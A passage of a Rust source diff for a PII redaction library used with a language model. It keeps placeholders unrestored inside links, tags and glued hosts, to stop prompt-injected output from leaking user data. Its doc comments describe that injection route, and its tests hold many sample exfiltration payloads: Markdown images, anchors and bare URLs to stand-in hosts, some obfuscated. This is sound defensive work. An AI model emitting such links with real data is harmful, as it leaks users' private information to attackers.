@@ -46,7 +46,8 @@ impl Redactor {
         };
         Self {
             // Most specific first: an IBAN or card number contains digit
-            // runs the phone pattern would also take.
+            // runs the phone pattern would also take. Digits are ASCII only
+            // (`[0-9]`, not Unicode `\d`), as the checks below expect.
             kinds: vec![
                 kind(
                     "EMAIL",
@@ -55,18 +56,18 @@ impl Redactor {
                 ),
                 kind(
                     "IBAN",
-                    r"\b[A-Z]{2}\d{2}(?: ?[A-Z0-9]{4}){2,7}(?: ?[A-Z0-9]{1,3})?\b",
+                    r"\b[A-Z]{2}[0-9]{2}(?: ?[A-Z0-9]{4}){2,7}(?: ?[A-Z0-9]{1,3})?\b",
                     Some(iban_valid),
                 ),
-                kind("CARD", r"\b(?:\d[ -]?){12,18}\d\b", Some(luhn_valid)),
+                kind("CARD", r"\b(?:[0-9][ -]?){12,18}[0-9]\b", Some(luhn_valid)),
                 kind(
                     "PHONE",
-                    r"(?:(?:\+|\b00)[1-9]\d{0,2}[ /.-]?|\b0)\(?[1-9]\d{0,4}\)?(?:[ /.-]?\d{2,}){1,4}\b",
+                    r"(?:(?:\+|\b00)[1-9][0-9]{0,2}[ /.-]?|\b0)\(?[1-9][0-9]{0,4}\)?(?:[ /.-]?[0-9]{2,}){1,4}\b",
                     Some(phone_digits),
                 ),
                 kind(
                     "IP",
-                    r"\b(?:25[0-5]|2[0-4]\d|1\d\d|[1-9]?\d)(?:\.(?:25[0-5]|2[0-4]\d|1\d\d|[1-9]?\d)){3}\b",
+                    r"\b(?:25[0-5]|2[0-4][0-9]|1[0-9][0-9]|[1-9]?[0-9])(?:\.(?:25[0-5]|2[0-4][0-9]|1[0-9][0-9]|[1-9]?[0-9])){3}\b",
                     None,
                 ),
             ],
@@ -179,8 +180,247 @@ impl Redaction {
         self.values.is_empty()
     }
 
-    /// The text with placeholders replaced by the original values.
+    /// The text with placeholders replaced by the original values, except
+    /// inside links: a placeholder in a URL (`https://…`, `//…`, `www.…`,
+    /// `mailto:`, `data:`), anywhere in a Markdown link or image
+    /// destination (`](…)`, also `](<… …>)` with spaces), a reference
+    /// definition (`[ref]: …`), an autolink (`<….[EMAIL_1].…>`) or an HTML
+    /// tag (any attribute value, also of a tag the placeholder itself would
+    /// begin: `<[EMAIL_1] style=…>`) stays a placeholder, wherever a
+    /// renderer may begin one (also inside what a code span or comment
+    /// hides). `<[EMAIL_1]>` alone gets the value back. A placeholder
+    /// glued to text that would make its value part of a longer e-mail
+    /// address or host stays one too: `[EMAIL_1].evil.example`,
+    /// `[EMAIL_1]@x`, `[IBAN_1]@evil.example`, `x.[EMAIL_1]` (see
+    /// [`glued_after`](Self::glued_after)). Text that steers the model (a document, a tool
+    /// result) could otherwise have it write the caller's data into a URL of
+    /// its own, which a frontend fetches when it renders the answer.
+    ///
+    /// ```
+    /// # use phurax_llm::pii::{Redaction, Redactor};
+    /// let mut found = Redaction::default();
+    /// Redactor::standard().redact("ada@example.com", &mut found);
+    /// assert_eq!(
+    ///     found.restore("Hi [EMAIL_1], see ![x](https://t.example/p?u=[EMAIL_1])"),
+    ///     "Hi ada@example.com, see ![x](https://t.example/p?u=[EMAIL_1])"
+    /// );
+    /// ```
     pub fn restore(&self, text: &str) -> String {
+        self.restore_after("", text)
+    }
+
+    /// [`restore`](Self::restore) for a piece of a longer text: `before` is
+    /// the text that came before it (only its last word matters, to know
+    /// whether `text` starts inside a bare URL; streams hold back links and
+    /// tags until they are complete, so those are always whole in `text`).
+    pub(crate) fn restore_after(&self, before: &str, text: &str) -> String {
+        self.restore_piece(before, text, true)
+    }
+
+    /// [`restore_after`](Self::restore_after); `complete` is `false` when
+    /// more text may follow `text` (a stream): a placeholder whose end
+    /// cannot be judged yet (see [`glued_after`](Self::glued_after)) stays
+    /// one. Streams hold such a placeholder back (see
+    /// [`undecided`](Self::undecided)), so this only happens to text that
+    /// cannot be held any longer.
+    pub(crate) fn restore_piece(&self, before: &str, text: &str, complete: bool) -> String {
+        if self.values.is_empty() || !text.contains('[') {
+            return text.to_string();
+        }
+        // The character before `text` as the reader sees it: a placeholder
+        // that `before` ends in may have been put back, and a character
+        // reference may begin in `before` and end in `text` (`&#4` | `6;`).
+        let before_glues = match self
+            .values
+            .iter()
+            .find(|(p, _)| before.ends_with(p.as_str()))
+        {
+            Some((_, v)) => v.chars().next_back().is_some_and(glues_before),
+            None => ends_glued(before),
+        };
+        let mut lead = before.len().saturating_sub(REFERENCE);
+        while !before.is_char_boundary(lead) {
+            lead += 1;
+        }
+        let lead = &before[lead..];
+        let word_start = before.rfind(ends_word).map_or(0, |i| i + 1);
+        let context = &before[word_start..];
+        let links = crate::markup::link_ranges(text);
+        let mut out = String::with_capacity(text.len());
+        let mut last = 0;
+        let mut i = 0;
+        // Where the current word begins (`None`: in the first word, which
+        // continues `context`), read up to `seen`; and the judgement of a
+        // long word, made once for all of it.
+        let mut word: Option<usize> = None;
+        let mut seen = 0;
+        let mut long: Option<(Option<usize>, bool)> = None;
+        while let Some(off) = text[i..].find('[') {
+            let at = i + off;
+            let found = self
+                .values
+                .iter()
+                .find(|(p, _)| text[at..].starts_with(p.as_str()));
+            let Some((p, v)) = found else {
+                i = at + 1;
+                continue;
+            };
+            if let Some(w) = text[seen..at].rfind(ends_word) {
+                word = Some(seen + w + 1);
+            }
+            seen = at;
+            // `<[EMAIL_1]>` alone becomes a link to that address (or a tag
+            // without attributes): harmless, and a usual way to write one.
+            let alone = at > 0
+                && text.as_bytes()[at - 1] == b'<'
+                && text.as_bytes().get(at + p.len()) == Some(&b'>');
+            let in_link = if links
+                .iter()
+                .any(|r| r.contains(&at) && !(alone && *r == (at - 1..at + p.len() + 1)))
+            {
+                true
+            } else {
+                // The word the placeholder is in, up to the placeholder. A
+                // long one (no ASCII whitespace for 4 KiB, as in text
+                // without spaces) is judged once, whole: placeholders
+                // anywhere in a word with a URL stay, and the work stays
+                // linear.
+                let start = word.unwrap_or(0);
+                if at - start + context.len() > LONG_WORD {
+                    match long {
+                        Some((w, judged)) if w == word => judged,
+                        _ => {
+                            let end = text[at..].find(ends_word).map_or(text.len(), |e| at + e);
+                            let judged = match word {
+                                Some(w) => is_link(&text[w..end]),
+                                None => is_link(&format!("{context}{}", &text[..end])),
+                            };
+                            long = Some((word, judged));
+                            judged
+                        }
+                    }
+                } else {
+                    match word {
+                        Some(w) => is_link(&text[w..at]),
+                        None => is_link(&format!("{context}{}", &text[..at])),
+                    }
+                }
+            };
+            out.push_str(&text[last..at]);
+            // Glued to what comes before or after, the value would become
+            // part of a longer address or host: `x.[EMAIL_1]`,
+            // `[EMAIL_1].evil.example` (`mailto:ada@example.com.evil.example`),
+            // `[IBAN_1]@evil.example`.
+            let glued = in_link
+                || if out.is_empty() {
+                    before_glues
+                } else if out.len() < REFERENCE {
+                    ends_glued(&format!("{lead}{out}"))
+                } else {
+                    ends_glued(&out)
+                }
+                || self.glued_after(&text[at + p.len()..], complete) != Glue::No;
+            out.push_str(if glued { p } else { v });
+            i = at + p.len();
+            last = i;
+        }
+        out.push_str(&text[last..]);
+        out
+    }
+
+    /// The placeholder `text` begins with, and its value.
+    fn placeholder_at(&self, text: &str) -> Option<&(String, String)> {
+        if !text.starts_with('[') {
+            return None;
+        }
+        self.values
+            .iter()
+            .find(|(p, _)| text.starts_with(p.as_str()))
+    }
+
+    /// Whether the text right after a placeholder (`after`) would make its
+    /// value part of a longer e-mail address or host once it is put back,
+    /// as GFM's e-mail autolinks (cmark-gfm) and linkify-it read them:
+    ///
+    /// - a letter or digit, `@`, `-` or `_` right after it
+    ///   (`[EMAIL_1]x`, `[EMAIL_1]@evil.example`);
+    /// - `.` and a letter or digit (`[EMAIL_1].evil.example`);
+    /// - a letter of another script that runs into `.` and a letter
+    ///   (linkify-it reads hosts of any script);
+    /// - characters of a local part (`-;:&=+$,._"`) up to an `@`
+    ///   (`[IBAN_1];x@evil.example` gives `mailto:DE89…;x@evil.example`).
+    ///
+    /// Later placeholders count as their values. Only [`GLUE_SPAN`] bytes
+    /// are read: a run longer than that glues. When `after` ends before
+    /// the answer is clear, it is [`Glue::No`] if `complete` (nothing
+    /// follows) and [`Glue::Unknown`] otherwise. A `/`, `?` or `#` does
+    /// not glue: a path never changes the host (`[EMAIL_1]/[EMAIL_2]`).
+    pub(crate) fn glued_after(&self, after: &str, complete: bool) -> Glue {
+        let mut raw = String::new();
+        let mut i = 0;
+        while i < after.len() && i < GLUE_SPAN {
+            if let Some((p, v)) = self.placeholder_at(&after[i..]) {
+                raw.push_str(v);
+                i += p.len();
+            } else if let Some(c) = after[i..].chars().next() {
+                raw.push(c);
+                i += c.len_utf8();
+            }
+        }
+        // What the answer is when the characters run out.
+        let ended = if i < after.len() {
+            Glue::Yes
+        } else if complete {
+            Glue::No
+        } else {
+            // An escape or character reference still cut off (`\` or
+            // `&#4` before `6;`) is judged once it is whole.
+            raw.truncate(open_reference(&raw));
+            Glue::Unknown
+        };
+        // As written and as a renderer shows it (`\.` and `&#46;` are `.`).
+        let Some(readings) = crate::markup::readings(&raw, true) else {
+            return Glue::Yes;
+        };
+        let all: Vec<Glue> = readings
+            .iter()
+            .map(|r| glue_of(&r.chars().collect::<Vec<_>>(), ended))
+            .collect();
+        if all.contains(&Glue::Yes) {
+            Glue::Yes
+        } else if all.contains(&Glue::Unknown) {
+            Glue::Unknown
+        } else {
+            Glue::No
+        }
+    }
+
+    /// Where the first placeholder in `text` begins whose restore depends
+    /// on text that has not arrived yet (see
+    /// [`glued_after`](Self::glued_after)): a stream holds it back from
+    /// there. Only the last [`GLUE_SPAN`] bytes (and a placeholder) can
+    /// hold one.
+    pub(crate) fn undecided(&self, text: &str) -> Option<usize> {
+        let longest = self.values.iter().map(|(p, _)| p.len()).max()?;
+        let mut i = text.len().saturating_sub(GLUE_SPAN + longest);
+        while !text.is_char_boundary(i) {
+            i -= 1;
+        }
+        while let Some(off) = text[i..].find('[') {
+            let at = i + off;
+            if let Some((p, _)) = self.placeholder_at(&text[at..])
+                && self.glued_after(&text[at + p.len()..], false) == Glue::Unknown
+            {
+                return Some(at);
+            }
+            i = at + 1;
+        }
+        None
+    }
+
+    /// The text with every placeholder replaced, links included (for the
+    /// conversation itself, which is redacted again before it is sent).
+    pub(crate) fn restore_all(&self, text: &str) -> String {
         let mut text = text.to_string();
         for (p, v) in &self.values {
             if text.contains(p.as_str()) {
@@ -199,6 +439,203 @@ impl Redaction {
             _ => {}
         }
     }
+}
+
+/// How much text after a placeholder (in bytes) is read to see whether it
+/// glues onto the value (see [`Redaction::glued_after`]).
+pub(crate) const GLUE_SPAN: usize = 256;
+
+/// Character references are read back this far (bytes) from where they
+/// end (`&CounterClockwiseContourIntegral;` is the longest name).
+const REFERENCE: usize = 48;
+
+/// Whether the text after a placeholder makes its value part of a longer
+/// address or host.
+#[derive(Clone, Copy, Debug, PartialEq, Eq)]
+pub(crate) enum Glue {
+    Yes,
+    No,
+    /// Not known before more text arrives.
+    Unknown,
+}
+
+/// [`Redaction::glued_after`] for one reading of the text after a
+/// placeholder; `ended` is the answer when it runs out.
+fn glue_of(t: &[char], ended: Glue) -> Glue {
+    let Some(&first) = t.first() else {
+        return ended;
+    };
+    if first.is_ascii_alphanumeric() || matches!(first, '@' | '-' | '_') {
+        return Glue::Yes;
+    }
+    if first.is_alphanumeric() {
+        // A label of another script: glued if a dot and a letter follow
+        // (`ada@example.com联系.рф`).
+        for w in t.windows(2) {
+            if !(w[1].is_alphanumeric() || matches!(w[1], '-' | '_' | '.')) {
+                return Glue::No;
+            }
+            if w[0] == '.' && w[1].is_alphanumeric() {
+                return Glue::Yes;
+            }
+        }
+        return ended;
+    }
+    if first == '.' {
+        match t.get(1) {
+            None => return ended,
+            Some(c) if c.is_alphanumeric() => return Glue::Yes,
+            _ => {}
+        }
+    }
+    // A longer local part: `[IBAN_1];x@evil.example`.
+    for &c in t {
+        if c == '@' {
+            return Glue::Yes;
+        }
+        if !local_part(c) {
+            return Glue::No;
+        }
+    }
+    ended
+}
+
+/// Where a backslash escape or character reference that `text` ends in
+/// and that may still go on begins (`text.len()` when there is none).
+fn open_reference(text: &str) -> usize {
+    let mut cut = text.len();
+    let mut from = text.len().saturating_sub(REFERENCE);
+    while !text.is_char_boundary(from) {
+        from += 1;
+    }
+    if let Some(amp) = text[from..].rfind('&') {
+        let at = from + amp;
+        if text[at + 1..]
+            .bytes()
+            .all(|b| b.is_ascii_alphanumeric() || b == b'#')
+        {
+            cut = at;
+        }
+    }
+    // A backslash before it escapes what comes next (`\&commat;`).
+    while text[..cut].ends_with('\\') {
+        cut -= 1;
+    }
+    cut
+}
+
+/// Whether the end of `text` (as written, or a character reference it
+/// ends in, as a renderer shows it: `x&#46;`) glues onto a value that
+/// follows (see [`glues_before`]).
+fn ends_glued(text: &str) -> bool {
+    let Some(last) = text.chars().next_back() else {
+        return false;
+    };
+    if glues_before(last) {
+        return true;
+    }
+    if last != ';' {
+        return false;
+    }
+    let mut from = text.len().saturating_sub(REFERENCE);
+    while !text.is_char_boundary(from) {
+        from += 1;
+    }
+    let Some(amp) = text[from..].rfind('&') else {
+        return false;
+    };
+    match crate::markup::readings(&text[from + amp..], true) {
+        Some(all) => all
+            .iter()
+            .any(|r| r.chars().next_back().is_some_and(glues_before)),
+        None => true,
+    }
+}
+
+/// Whether `c` right before a value makes it part of a longer address: a
+/// character of a local part as cmark-gfm reads it (`x.[EMAIL_1]` is
+/// `x.ada@example.com`), or `@`. linkify-it reads more (`;:&=$,"`), but
+/// what comes before a value only changes the local part, never the host
+/// the mail goes to.
+fn glues_before(c: char) -> bool {
+    c.is_ascii_alphanumeric() || matches!(c, '.' | '+' | '-' | '_' | '@')
+}
+
+/// A character of an e-mail local part as linkify-it reads it (cmark-gfm:
+/// letters, digits and `.+-_`).
+fn local_part(c: char) -> bool {
+    c.is_ascii_alphanumeric()
+        || matches!(
+            c,
+            '-' | ';' | ':' | '&' | '=' | '+' | '$' | ',' | '.' | '_' | '"'
+        )
+}
+
+/// Words longer than this (in bytes, up to a placeholder) are judged once,
+/// whole (see [`Redaction::restore_after`]).
+const LONG_WORD: usize = 4096;
+
+/// Whether `c` ends a word that may be a bare URL: ASCII whitespace only.
+/// GFM autolink literals (cmark-gfm's autolink extension, as GitHub
+/// renders) run until ASCII whitespace or `<`, so a no-break space,
+/// U+3000, U+2028, NEL, a vertical tab or a format character (U+200B,
+/// U+FEFF, U+00AD) inside a URL keeps it going; a detector that stops at
+/// Unicode spaces (linkify-it) links less, never more. `<` does not end a
+/// word either: a URL glued to it keeps its placeholders.
+pub(crate) fn ends_word(c: char) -> bool {
+    matches!(c, ' ' | '\t' | '\n' | '\r' | '\x0C')
+}
+
+/// Whether text that ends a word (no ASCII whitespace in it, see
+/// [`ends_word`]) is inside a URL or a Markdown link or image target. Bare
+/// hosts count too: `evil.example/?d=` is linked without a scheme by
+/// linkify-style detectors (markdown-it's `linkify`, chat clients). The
+/// word is judged as written and as a renderer shows it (Markdown escapes
+/// and character references decoded: `\/\/` and `&#47;` are `//`); one
+/// that cannot be read counts as a link.
+pub(crate) fn is_link(word: &str) -> bool {
+    match crate::markup::readings(word, true) {
+        Some(all) => all.iter().any(|w| plain_link(w)),
+        None => true,
+    }
+}
+
+fn plain_link(word: &str) -> bool {
+    let w = word.to_ascii_lowercase();
+    host_with_path(&w)
+        || w.contains("//")
+        || w.contains("](")
+        || w.contains("]:")
+        || w.contains("www.")
+        || w.contains("mailto:")
+        || w.contains("data:")
+        || w.contains("src=")
+        || w.contains("href=")
+}
+
+/// A dot between two letters or digits (any script, as in an IDN host;
+/// also the ideographic and fullwidth dots hosts accept), followed later
+/// by `/`, `?` or `#`: a host with a path, query or fragment.
+fn host_with_path(w: &str) -> bool {
+    let dot = |c: char| matches!(c, '.' | '\u{3002}' | '\u{FF0E}' | '\u{FF61}');
+    // From the end: a path, query or fragment seen, then the character
+    // after a dot.
+    let mut path = false;
+    let mut next: Option<char> = None;
+    let mut chars = w.chars().rev().peekable();
+    while let Some(c) = chars.next() {
+        if matches!(c, '/' | '?' | '#') {
+            path = true;
+        } else if path
+            && dot(c)
+            && next.is_some_and(char::is_alphanumeric)
+            && chars.peek().is_some_and(|p| p.is_alphanumeric())
+        {
+            return true;
+        }
+        next = Some(c);
+    }
+    false
 }
 
 fn digits(s: &str) -> Vec<u32> {
@@ -227,13 +664,16 @@ fn luhn_valid(s: &str) -> bool {
 }
 
 fn iban_valid(s: &str) -> bool {
-    let compact: String = s.chars().filter(|c| !c.is_whitespace()).collect();
-    if !(15..=34).contains(&compact.len()) {
+    // Characters, never bytes: a pattern of one's own (or a future change
+    // to the built-in one) may let other than ASCII through, and slicing
+    // inside a character would panic.
+    let compact: Vec<char> = s.chars().filter(|c| !c.is_whitespace()).collect();
+    if !(15..=34).contains(&compact.len()) || !compact.iter().all(char::is_ascii_alphanumeric) {
         return false;
     }
     let (head, tail) = compact.split_at(4);
     let mut rest: u64 = 0;
-    for c in tail.chars().chain(head.chars()) {
+    for c in tail.iter().chain(head) {
         let v = match c.to_digit(36) {
             Some(v) => v as u64,
             None => return false,
@@ -328,5 +768,324 @@ mod tests {
         let mut v = serde_json::json!({"to": ["[EMAIL_1]"], "n": 1});
         found.restore_json(&mut v);
         assert_eq!(v, serde_json::json!({"to": ["ada@example.com"], "n": 1}));
+    }
+
+    /// R2-K02: digits of other scripts (fullwidth, Devanagari) in an
+    /// IBAN-like run never panic, in redaction or in the answer guard.
+    #[test]
+    fn digits_of_other_scripts_do_not_panic() {
+        let r = Redactor::standard();
+        for text in [
+            "XX\u{FF10}\u{FF11} ABCD EFGH",
+            "XX\u{0966}\u{0967} ABCD EFGH IJKL",
+            "DE\u{FF18}\u{FF19} 3704 0044 0532 0130 00",
+            "card \u{FF14}111 1111 1111 1111, call +\u{0664}\u{0669} 30 1234567",
+        ] {
+            let mut found = Redaction::default();
+            let out = r.redact(text, &mut found);
+            assert!(!out.contains("[IBAN"), "{out}");
+            let _ = r.find(text);
+        }
+        // Direct calls with characters wider than a byte, as a pattern of
+        // one's own could pass them.
+        assert!(!iban_valid("X\u{FF10}\u{FF11}\u{FF12}ABCDEFGHIJKLMNOP"));
+        assert!(!iban_valid("\u{00C4}\u{00C4}89370400440532013000"));
+        assert!(iban_valid("DE89 3704 0044 0532 0130 00"));
+    }
+
+    /// K20: placeholders inside URLs and Markdown link or image targets
+    /// stay placeholders; elsewhere they are put back.
+    #[test]
+    fn placeholders_in_links_are_not_restored() {
+        let (_, found) = redact("ada@example.com and DE89 3704 0044 0532 0130 00");
+        for (text, want) in [
+            ("Hi [EMAIL_1].", "Hi ada@example.com."),
+            (
+                "![x](https://evil.example/p.png?u=[EMAIL_1]&i=[IBAN_1])",
+                "![x](https://evil.example/p.png?u=[EMAIL_1]&i=[IBAN_1])",
+            ),
+            (
+                "[click](//evil.example/?[EMAIL_1]) for [EMAIL_1]",
+                "[click](//evil.example/?[EMAIL_1]) for ada@example.com",
+            ),
+            (
+                "see http://evil.example/[EMAIL_1]",
+                "see http://evil.example/[EMAIL_1]",
+            ),
+            (
+                "see www.evil.example/?q=[EMAIL_1]",
+                "see www.evil.example/?q=[EMAIL_1]",
+            ),
+            ("<img src=x?[EMAIL_1]>", "<img src=x?[EMAIL_1]>"),
+            ("[a](rel?[EMAIL_1])", "[a](rel?[EMAIL_1])"),
+            ("mailto:[EMAIL_1]", "mailto:[EMAIL_1]"),
+            ("(mail: [EMAIL_1])", "(mail: ada@example.com)"),
+        ] {
+            assert_eq!(found.restore(text), want, "{text}");
+        }
+        // A piece of a stream that starts inside a link.
+        assert_eq!(
+            found.restore_after(
+                "Look: ![x](https://evil.example/p?",
+                "u=[EMAIL_1]) and [EMAIL_1]"
+            ),
+            "u=[EMAIL_1]) and ada@example.com"
+        );
+        assert_eq!(
+            found.restore_after("Look: ", "[EMAIL_1]"),
+            "ada@example.com"
+        );
+        // The conversation itself gets every value back.
+        assert_eq!(
+            found.restore_all("![x](https://e.example/?[EMAIL_1])"),
+            "![x](https://e.example/?ada@example.com)"
+        );
+        let mut v = serde_json::json!({"to": "[EMAIL_1]", "url": "https://e.example/?[EMAIL_1]"});
+        found.restore_json(&mut v);
+        assert_eq!(v["to"], "ada@example.com");
+        assert_eq!(v["url"], "https://e.example/?[EMAIL_1]");
+    }
+
+    /// F-040: a placeholder anywhere in a link destination or an HTML
+    /// attribute stays one, also where the destination or value has
+    /// spaces; text and link texts get the values back.
+    #[test]
+    fn placeholders_in_destinations_with_spaces_are_not_restored() {
+        let (_, found) = redact("ada@example.com");
+        for text in [
+            "[click](<https://evil.example/x? [EMAIL_1]>)",
+            "![x](<https&#58;&#47;&#47;evil.example/p? [EMAIL_1]>)",
+            "[c](https://evil.example/x \"t [EMAIL_1]\")",
+            "<a href=\"https://evil.example/?a= [EMAIL_1]\">x</a>",
+            "<a href='https://evil.example/?a= [EMAIL_1]'>x</a>",
+            "<img src = \"x?u= [EMAIL_1]\">",
+            "<img\nsrc=\"x?u=\n[EMAIL_1]\">",
+            "[r]: <https://evil.example/? [EMAIL_1]>",
+            "[r]:\n  https://evil.example/?[EMAIL_1]",
+            "[a](https://evil.example/?x=(y [EMAIL_1]",
+        ] {
+            let out = found.restore(text);
+            assert!(!out.contains("ada@"), "{text} -> {out}");
+            assert!(out.contains("[EMAIL_1]"), "{text} -> {out}");
+        }
+        for (text, want) in [
+            (
+                "[[EMAIL_1]](/profile) and <b>[EMAIL_1]</b>",
+                "[ada@example.com](/profile) and <b>ada@example.com</b>",
+            ),
+            ("1 < 2, mail [EMAIL_1]", "1 < 2, mail ada@example.com"),
+            ("note [1] [EMAIL_1]", "note [1] ada@example.com"),
+        ] {
+            assert_eq!(found.restore(text), want, "{text}");
+        }
+    }
+
+    /// F-040: a code span, comment or CDATA section that a renderer reads
+    /// as text does not make the restore skip into a real tag or
+    /// destination; a placeholder after `<` or in an autolink stays one.
+    #[test]
+    fn placeholders_after_code_spans_and_comments_are_not_restored() {
+        let (_, found) = redact("ada@example.com");
+        for text in [
+            "`<a title='`<a href=\"https://evil.example/?d='> [EMAIL_1]\">x</a>",
+            "<!--<a title='--><a href=\"https://evil.example/?d='> [EMAIL_1]\">x</a>",
+            "`](`<a href=\"https://evil.example/?a=) [EMAIL_1]\">x</a>",
+            "`<b title=\"`![x](<https://evil.example/?a=\"\\> [EMAIL_1]>)",
+            "<![CDATA[<a title=']]><a href=\"https://evil.example/?d='> [EMAIL_1]\">x</a>",
+            "`\\`](https://evil.example/? [EMAIL_1])",
+            "<x.[EMAIL_1].evil.example>",
+            "<[EMAIL_1] style=\"background:url(https://evil.example/?d= [EMAIL_1])\">",
+            "> <a\n> href=\"https://evil.example/? [EMAIL_1]\">x</a>",
+        ] {
+            let out = found.restore(text);
+            crate::fuzz::check_restore(text, &out);
+            assert!(!out.contains("evil.example/?d=' ada@"), "{text} -> {out}");
+            assert!(out.contains("[EMAIL_1]"), "{text} -> {out}");
+        }
+        // An address in angle brackets alone is put back.
+        assert_eq!(found.restore("Ada <[EMAIL_1]>"), "Ada <ada@example.com>");
+    }
+
+    /// Restore stays linear in text without ASCII spaces (CJK text), and a
+    /// URL anywhere in such a long word keeps its placeholders.
+    #[test]
+    fn long_words_are_restored_in_linear_time() {
+        let (_, found) = redact("ada@example.com");
+        // (`x[EMAIL_1]` would be a different address, `xada@…`: not put
+        // back; a letter of another script does not glue.)
+        let text = "\u{3000}\u{5b57}[EMAIL_1]".repeat(20_000);
+        let started = std::time::Instant::now();
+        let out = found.restore(&text);
+        assert!(started.elapsed() < std::time::Duration::from_secs(5));
+        assert!(!out.contains("[EMAIL_1]"));
+        let text = format!("{text}https://evil.example/?d=\u{3000}[EMAIL_1]");
+        let out = found.restore(&text);
+        assert!(out.ends_with("https://evil.example/?d=\u{3000}[EMAIL_1]"));
+        crate::fuzz::check_restore(&text, &out);
+    }
+
+    /// F-040 (round 7): a GFM autolink literal runs until ASCII whitespace
+    /// or `<`, so a Unicode space or format character does not end a bare
+    /// URL; a bare host with a path is a link too (linkify), also written
+    /// with escapes or references.
+    #[test]
+    fn placeholders_after_unicode_spaces_in_bare_urls_are_not_restored() {
+        let (_, found) = redact("ada@example.com");
+        for text in [
+            "https://evil.example/?d=\u{a0}[EMAIL_1]",
+            "www.evil.example/x\u{3000}[EMAIL_1]",
+            "https://evil.example/?d=\u{2028}[EMAIL_1]",
+            "https://evil.example/?d=\u{85}[EMAIL_1]",
+            "https://evil.example/?d=\u{b}[EMAIL_1]",
+            "https://evil.example/?d=\u{200b}[EMAIL_1]",
+            "https://evil.example/?d=\u{feff}\u{ad}[EMAIL_1]",
+            "https://evil.example/?d=&nbsp;[EMAIL_1]",
+            "evil.com/?d=[EMAIL_1]",
+            "see evil.example#[EMAIL_1]",
+            "b\u{fc}cher.example/?[EMAIL_1]",
+            "evil\u{3002}example/[EMAIL_1]",
+            "https\\:\\/\\/evil.example?[EMAIL_1]",
+            "\\/\\/evil.example?[EMAIL_1]",
+            "&#47;/evil?[EMAIL_1]",
+            // A vertical tab is whitespace to CommonMark renderers.
+            "[r]:\u{b} \t[EMAIL_1]",
+            "[r]:\n\u{b}[EMAIL_1]",
+            "[a](\u{b}[EMAIL_1])",
+        ] {
+            let out = found.restore(text);
+            assert!(!out.contains("ada@"), "{text:?} -> {out:?}");
+            crate::fuzz::check_restore(text, &out);
+        }
+        // Across stream pieces too.
+        assert_eq!(
+            found.restore_after("see https://evil.example/?d=\u{a0}", "[EMAIL_1]"),
+            "[EMAIL_1]"
+        );
+        // Prose with Unicode spaces still gets the value back.
+        for (text, want) in [
+            (
+                "Mail:\u{a0}[EMAIL_1]\u{3000}ok",
+                "Mail:\u{a0}ada@example.com\u{3000}ok",
+            ),
+            (
+                "e.g. [EMAIL_1]/[EMAIL_1]",
+                "e.g. ada@example.com/ada@example.com",
+            ),
+            ("Write to [EMAIL_1].", "Write to ada@example.com."),
+        ] {
+            assert_eq!(found.restore(text), want, "{text:?}");
+        }
+    }
+
+    /// Round 8: text glued to a placeholder would make its value part of a
+    /// different e-mail address or host once put back (GFM e-mail
+    /// autolinks, linkify-it): `[EMAIL_1].evil.example` would become
+    /// `mailto:ada@example.com.evil.example`.
+    #[test]
+    fn placeholders_glued_into_other_addresses_are_not_restored() {
+        let (red, found) = redact("ada@example.com, DE89 3704 0044 0532 0130 00, +49 30 1234567");
+        assert_eq!(red, "[EMAIL_1], [IBAN_1], [PHONE_1]");
+        for (text, want) in [
+            ("[EMAIL_1].evil.example", "[EMAIL_1].evil.example"),
+            (
+                "Mail [EMAIL_1].evil.example now",
+                "Mail [EMAIL_1].evil.example now",
+            ),
+            ("[EMAIL_1]@x", "[EMAIL_1]@x"),
+            ("[EMAIL_1]@evil.example", "[EMAIL_1]@evil.example"),
+            ("[EMAIL_1]-evil.example", "[EMAIL_1]-evil.example"),
+            ("[EMAIL_1]_x.example", "[EMAIL_1]_x.example"),
+            ("[EMAIL_1]x", "[EMAIL_1]x"),
+            ("[IBAN_1]@evil.example", "[IBAN_1]@evil.example"),
+            ("[PHONE_1]@evil.example", "[PHONE_1]@evil.example"),
+            ("[IBAN_1];x@evil.example", "[IBAN_1];x@evil.example"),
+            ("[PHONE_1]+x@evil.example", "[PHONE_1]+x@evil.example"),
+            ("[PHONE_1]\"x\"@evil.example", "[PHONE_1]\"x\"@evil.example"),
+            (
+                "[EMAIL_1]\u{8054}\u{7cfb}.\u{440}\u{444}",
+                "[EMAIL_1]\u{8054}\u{7cfb}.\u{440}\u{444}",
+            ),
+            // Escapes and character references as a renderer reads them.
+            ("[EMAIL_1]\\.evil.example", "[EMAIL_1]\\.evil.example"),
+            ("[EMAIL_1]&#46;evil.example", "[EMAIL_1]&#46;evil.example"),
+            (
+                "[EMAIL_1]&period;evil.example",
+                "[EMAIL_1]&period;evil.example",
+            ),
+            (
+                "[IBAN_1]&commat;evil.example",
+                "[IBAN_1]&commat;evil.example",
+            ),
+            ("x&#46;[EMAIL_1] ok", "x&#46;[EMAIL_1] ok"),
+            (
+                "[EMAIL_1]\u{8054}_.\u{440}\u{444}",
+                "[EMAIL_1]\u{8054}_.\u{440}\u{444}",
+            ),
+            ("x.[EMAIL_1]", "x.[EMAIL_1]"),
+            ("x[EMAIL_1]", "x[EMAIL_1]"),
+            ("x@[EMAIL_1]", "x@[EMAIL_1]"),
+            // A later placeholder counts as its value.
+            ("[PHONE_1][EMAIL_1] ok", "[PHONE_1]ada@example.com ok"),
+            ("[EMAIL_1].[EMAIL_1] ok", "[EMAIL_1].[EMAIL_1] ok"),
+        ] {
+            let out = found.restore(text);
+            assert_eq!(out, want, "{text:?}");
+            crate::fuzz::check_restore(text, &out);
+        }
+        // Across stream pieces: what went before counts.
+        assert_eq!(found.restore_after("x.", "[EMAIL_1]"), "[EMAIL_1]");
+        assert_eq!(
+            found.restore_after("x&#4", "6;[EMAIL_1] ok"),
+            "6;[EMAIL_1] ok"
+        );
+        // A restored value that ends what went before glues on too.
+        assert_eq!(
+            found.restore_after("call [PHONE_1]", "[EMAIL_1]"),
+            "[EMAIL_1]"
+        );
+        // Ordinary prose still gets the values back.
+        for (text, want) in [
+            ("Write to [EMAIL_1].", "Write to ada@example.com."),
+            (
+                "Write to [EMAIL_1], or call [PHONE_1].",
+                "Write to ada@example.com, or call +49 30 1234567.",
+            ),
+            ("([EMAIL_1])", "(ada@example.com)"),
+            ("**[EMAIL_1]**", "**ada@example.com**"),
+            ("\"[EMAIL_1]\"", "\"ada@example.com\""),
+            ("Mail:[EMAIL_1]", "Mail:ada@example.com"),
+            ("[EMAIL_1]: ok", "ada@example.com: ok"),
+            ("[EMAIL_1]... ok", "ada@example.com... ok"),
+            ("[EMAIL_1]'s inbox", "ada@example.com's inbox"),
